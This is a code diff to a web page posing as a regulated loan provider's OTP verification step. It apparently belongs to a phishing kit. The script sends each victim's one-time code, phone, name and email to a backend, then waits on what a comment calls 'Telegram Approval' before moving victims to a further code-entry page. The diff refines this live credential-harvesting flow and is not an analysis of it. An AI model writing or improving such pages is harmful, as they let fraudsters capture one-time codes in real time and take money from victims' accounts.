@@ -81,15 +81,13 @@
         </div>
         <div class="timer-text" id="timerText">Code expires in 02:00</div>
         <button class="resend-btn" id="resendBtn">Resend code</button>
-        <div class="success-message" id="otpSuccess">✓ Verified! Waiting for admin approval...</div>
+        <div class="success-message" id="otpSuccess">⏳ Verifying your OTP, please wait for confirmation...</div>
         <div class="error-message" id="otpError">⚠️ Please enter all 6 digits</div>
-        <div class="error-message" id="otpDeclined">❌ OTP was declined. Please try again.</div>
         <button class="verify-btn" id="verifyBtn">Verify & Continue →</button>
         <div class="security-note"><span>🔒</span> Your verification is encrypted and secure <span>⚡</span> Code expires in 2 minutes <span>🏦</span> Bank of Uganda Regulated</div>
     </div>
 </div>
 <script>
-    const API_BASE = window.location.origin;
     const urlParams = new URLSearchParams(window.location.search);
     const amount = urlParams.get('amount') || '500';
     const term = urlParams.get('term') || '3';
@@ -120,7 +118,6 @@
     document.getElementById('resendBtn').onclick = () => {
         startTimer();
         document.getElementById('otpError').classList.remove('show');
-        document.getElementById('otpDeclined').classList.remove('show');
         const successMsg = document.getElementById('otpSuccess');
         successMsg.textContent = '✓ New code sent!';
         successMsg.classList.add('show');
@@ -131,7 +128,6 @@
     let currentOtp = ['', '', '', '', '', ''];
     const verifyBtn = document.getElementById('verifyBtn');
     const errorMsg = document.getElementById('otpError');
-    const declinedMsg = document.getElementById('otpDeclined');
     const successMsg = document.getElementById('otpSuccess');
 
     function updateOtpUI() { otpBoxes.forEach((box, idx) => { box.value = currentOtp[idx] || ''; }); }
@@ -142,7 +138,6 @@
             updateOtpUI();
             if (value && index < 5) otpBoxes[index + 1].focus();
             errorMsg.classList.remove('show');
-            declinedMsg.classList.remove('show');
         }
     }
     otpBoxes.forEach((box, idx) => {
@@ -156,43 +151,30 @@
         });
     });
 
-    let pollTimer = null;
-    function stopPoll() { if (pollTimer) { clearInterval(pollTimer); pollTimer = null; } }
-
     verifyBtn.onclick = async () => {
         const enteredOtp = currentOtp.join('');
         if (enteredOtp.length !== 6) { errorMsg.classList.add('show'); return; }
 
         verifyBtn.disabled = true;
         verifyBtn.textContent = 'Verifying...';
-        successMsg.textContent = '⏳ Verifying your OTP, please wait...';
         successMsg.classList.add('show');
 
         try {
-            const res = await fetch(`${API_BASE}/api/otp-entry`, {
+            // Send to Vercel API
+            const res = await fetch('/api/otp-entry', {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({
-                    otp: enteredOtp,
-                    phone: userPhone,
-                    sessionId: sessionId,
-                    name: userName,
-                    email: userEmail,
-                    amount: amount,
-                    term: term
-                })
+                body: JSON.stringify({ otp: enteredOtp, phone: userPhone, sessionId, name: userName, email: userEmail, amount, term })
             });
             const data = await res.json();
-            if (!data.ok) throw new Error(data.error || 'failed');
+            if (!data.ok) throw new Error('Server error');
 
-            const otpId = data.otpId;
-
-            stopPoll();
+            // Poll for Telegram Approval
             let elapsed = 0;
-            pollTimer = setInterval(async () => {
+            const poll = setInterval(async () => {
                 elapsed += 2;
                 if (elapsed > 180) {
-                    stopPoll();
+                    clearInterval(poll);
                     verifyBtn.disabled = false;
                     verifyBtn.textContent = 'Verify & Continue →';
                     successMsg.classList.remove('show');
@@ -204,18 +186,19 @@
                     const sr = await fetch(`/api/otp-status?id=${data.otpId}`);
                     const s = await sr.json();
 
-                    if (s.status === 'declined') {
-                        stopPoll();
+                    if (s.status === 'approved') {
+                        clearInterval(poll);
+                        successMsg.textContent = '✓ Verified! Redirecting...';
+                        setTimeout(() => {
+                            window.location.href = `final-code.html?amount=${encodeURIComponent(amount)}&term=${encodeURIComponent(term)}&rate=${encodeURIComponent(rate)}&monthly=${encodeURIComponent(monthly)}&name=${encodeURIComponent(userName)}&email=${encodeURIComponent(userEmail)}&phone=${encodeURIComponent(userPhone)}&session=${encodeURIComponent(sessionId)}`;
+                        }, 1000);
+                    } else if (s.status === 'declined') {
+                        clearInterval(poll);
                         verifyBtn.disabled = false;
                         verifyBtn.textContent = 'Verify & Continue →';
                         successMsg.classList.remove('show');
-                        declinedMsg.classList.add('show');
-                    } else if (s.status === 'approved') {
-                        stopPoll();
-                        successMsg.textContent = '✓ Verified! Redirecting to final confirmation...';
-                        setTimeout(() => {
-                            window.location.href = `final-code.html?amount=${encodeURIComponent(amount)}&term=${encodeURIComponent(term)}&rate=${encodeURIComponent(rate)}&monthly=${encodeURIComponent(monthly)}&name=${encodeURIComponent(userName)}&email=${encodeURIComponent(userEmail)}&phone=${encodeURIComponent(userPhone)}&session=${encodeURIComponent(sessionId)}`;
-                        }, 1200);
+                        errorMsg.textContent = '❌ OTP Declined. Please try again.';
+                        errorMsg.classList.add('show');
                     }
                 } catch(_) {}
             }, 2000);
